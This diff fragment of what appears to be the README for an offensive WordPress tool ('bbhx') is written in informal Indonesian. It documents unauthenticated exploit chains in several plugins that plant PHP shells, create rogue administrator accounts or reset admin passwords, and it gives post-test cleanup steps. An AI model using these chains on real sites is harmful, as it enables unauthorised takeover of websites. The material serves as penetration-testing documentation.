+  - Efek samping: row `wp_wpr_preload_fonts` per (url,is_mobile) + file cache di `wp-content/cache/fonts/<blogid>/google-fonts/{css,fonts}/` (termasuk shell `.php`).
 - **Shell bisa ketinggalan di server** kalau verifikasi gagal (mis. zip revslider udah ekstrak tapi koneksi putus) — selalu bersih-bersih manual setelah tes.
 - **`brute` tanpa `-P`** pakai daftar password umum bawaan; tanpa `-U` pakai user `admin`.
 - **JSON mode**: kalau `shell` / `exploit` gagal total, tool langsung exit 1 tanpa output JSON (record `shell: null` gak sempat dicetak). Kalau sukses, stdout cuma JSON valid.
@@ -606,6 +670,8 @@ rm -f /tmp/bbhx_*
 - Akun admin yang dibikin modul ACF Extended (`bbhx_<6hex>`, role administrator): hapus lewat `php wp-cli.phar user delete <login>` atau wp-admin → Users (plus konten yang sempat dibuat akun itu kalau ada).
 - Modul The Events Calendar: (a) **password admin ID 1–3 ke-reset** (rantai A) — balikin kalau perlu; (b) **komentar `bbhx-<token>`** nempel di post event yang dipake delivery — hapus lewat `wp comment delete <id> --force` / Comments di wp-admin kalau mau bersih.
 - Modul ActivityPub: (a) **komentar `bbhx-ap*`** nempel di post yang dipake delivery — hapus lewat `wp comment delete <id> --force`; (b) **file cache** `wp-content/uploads/activitypub/emoji/<host>/*.php` (+ foldernya kalau kosong); (c) **proses payload server** (`php -S` port 80/8080) — kadang nyangkut sebagai orphan setelah run (serve payload sama; `taskkill` kalau ganggu); (d) temp `bbhx_ap_router.php` / `bbhx_ap_server.log` (dihapus pas stop; orphan bisa ninggalin).
+- Modul Gravity Forms: (a) **entry GF** yang kebikin tiap submit rung — hapus lewat wp-admin → Forms → Entries / `wp post delete` (form entry post type `gf_entry`) atau kosongkan `wp_gf_entry`; (b) **file polyglot** di `wp-content/uploads/gravity_forms/<form>-<hash>/tmp/` (async) atau `<y>/<m>/<nama>.*` (sync) — hapus file `bbhx*` / `gf_*` yang lo upload.
+- Modul WP Rocket: (a) **row beacon** di tabel `wp_wpr_preload_fonts` — `DELETE FROM wp_wpr_preload_fonts WHERE url LIKE '%<target>%'` (atau semua kalau lab); (b) **file cache** `wp-content/cache/fonts/<blogid>/google-fonts/fonts/<shell>` + CSS hasil rewrite di `.../css/`; (c) purge cache halaman (hapus `wp-content/cache/wp-rocket/<host>/`) biar link beacon/rewrite ilang; (d) cert/key temp `bbhx_wpr_cert.pem`/`bbhx_wpr_key.pem` + script `bbhx_wpr_server_*.php` (dihapus pas stop; orphan bisa ninggalin).
 - Hapus state/cookie lokal: `Remove-Item "$env:TEMP\bbhx_*" -Force`.
 
 ---
@@ -641,6 +707,8 @@ Isi bawaan **v2.5.0**:
 | `acf-extended` | 0.9.0.5 – 0.9.1.1 | CVE-2025-13486 | `form[render]` callable di `prepare_form()` → `call_user_func_array(wp_insert_user)` = bikin admin unauth (butuh halaman form ACF buat nonce) |
 | `the-events-calendar` | ≤ 6.17.3 | CVE-2026-78006 / 78159 | komentar event → block `wp:legacy-widget` → gadget `Lazy_Post_Collection` (`array_map(callback,ids)`) / callable `classes` map → `wp_update_user` reset admin unauth (butuh halaman event + komentar aktif + V2 template) |
 | `activitypub` | ≤ 9.4.3 | CVE-2026-131965 | komentar block `wp:activitypub/emoji` → remote media cache nyimpan file `.php` (Content-Disposition + rename `.webp` 256 char gagal) — butuh payload server ke-reach target |
+| `gravityforms` | ≤ 3.2.1 | CVE-2026-19513 | form File Upload: async multifile (`gf_page` + nonce `data-settings`) / sync submit nulis file polyglot ke `uploads/gravity_forms/<form>-<wp_hash>/` dgn nama asli; `.php` cuma mendarat kalau gate mimes lolos |
+| `wp-rocket` | ≤ 3.24.1 | CVE-2026-125812 | beacon `rocket_beacon` → Host Fonts Locally download CSS/font attacker → tulis `cache/fonts/<blogid>/google-fonts/fonts/<shell>` = RCE unauth (butuh payload server TLS ke-reach target) |
 
 ---
 
@@ -661,6 +729,8 @@ bbhx/
 │  ├─ mod-forms.php    # modul unauth: Forminator, Ninja Forms File Uploads, ACF Extended
 │  ├─ mod-tec.php      # modul unauth: The Events Calendar (CVE-2026-78006/78159)
 │  ├─ mod-activitypub.php # modul unauth: ActivityPub (CVE-2026-131965) emoji cache upload + payload server
+│  ├─ mod-gravityforms.php # modul unauth: Gravity Forms (CVE-2026-19513) form File Upload -> polyglot/php
+│  ├─ mod-wprocket.php # modul unauth: WP Rocket (CVE-2026-125812) beacon font + payload server TLS
 │  ├─ login.php        # strategi pasca-login: REST media, plugin zip, theme/plugin editor
 │  ├─ acquire.php      # orchestrator acquire_shell()
 │  └─ commands.php     # action CLI: scan/vuln/enum/brute/shell/cmd/exploit/selftest
@@ -685,3 +755,5 @@ Semua function tetap **global** (gak ada namespace/class baru kecuali `Http`); `
 - CVE-2026-78006 — The Events Calendar ≤ 6.17.4: object injection di `is_safe_widget_instance()` (guard `@unserialize(..., allowed_classes=false)` + `contains_object()` bisa di-bypass pakai ekor invalid; `enable_rendering_widget_copied()` forge `wp_hash` integrity) → gadget `Lazy_Post_Collection::__unserialize()` → `custom_unserialize()` → `array_map(callback, ids)` = RCE; fixed 6.17.4.1; Wordfence Argus (Chloe Chamberland), blog `wordfence.com/blog/2026/09/wordfence-argus-identifies-two-critical-unauthenticated-vulnerability-chains-leading-to-remote-code-execution-in-the-events-calendar-plugin`
 - CVE-2026-78159 — The Events Calendar ≤ 6.17.3: code injection via widget `classes` map — `Element_Classes::parse_array()` manggil value string yang `is_callable()` (gak dibatasi Closure) → `wp_update_user` reset admin; fixed 6.17.3.1; delivery lewat komentar `wp:legacy-widget` + moderation preview (`do_blocks()` atas HTML komentar di template V2 single-event); PoC: `github.com/abraxas/CVE-2026-78159`, GHSA-9c57-9fxg-8x9j
 - CVE-2026-131965 — ActivityPub 8.0.0 – 9.4.3: remote media cache gak tervalidasi pas nge-render komentar — unauthenticated arbitrary file upload (CWE-434); fixed 9.4.4 (`OUTPUT_FORMATS` jpg/png + lookup cuma nama format output); PoC wpscan (vizz77, University of Turin; WPVDB `bceac166-f8df-4afb-8ddf-a5e372d51b44`): serve broken-but-valid WebP + PHP di ekor dgn `Content-Disposition: filename=<251 'a'>.php` → rename `.webp` 256 char gagal → `.php` nyangkut di `uploads/activitypub/emoji/<domain>/`; CVSS 9.8 (CISA-ADP), Wordfence 8.1
+- CVE-2026-19513 — Gravity Forms ≤ 3.2.1: form File Upload / multifile unauth nulis file ke `uploads/gravity_forms/<form>-<wp_hash>/` (tmp async / `<y>/<m>` sync) dengan nama asli attacker + isi attacker; fixed 3.2.2 (gate `wp_check_filetype` / validasi chunk untuk tipe file gak didukung; `.php` dkk ditolak kecuali site nambah `upload_mimes`)
+- CVE-2026-125812 — WP Rocket ≤ 3.24.1: AJAX nopriv `rocket_beacon` nyimpen URL `preload_fonts` dari attacker → Host Fonts Locally download CSS + font dari server attacker dan nulis file ngikut path + ekstensi URL apa adanya (`.php`) → unauth RCE; fixed 3.24.2
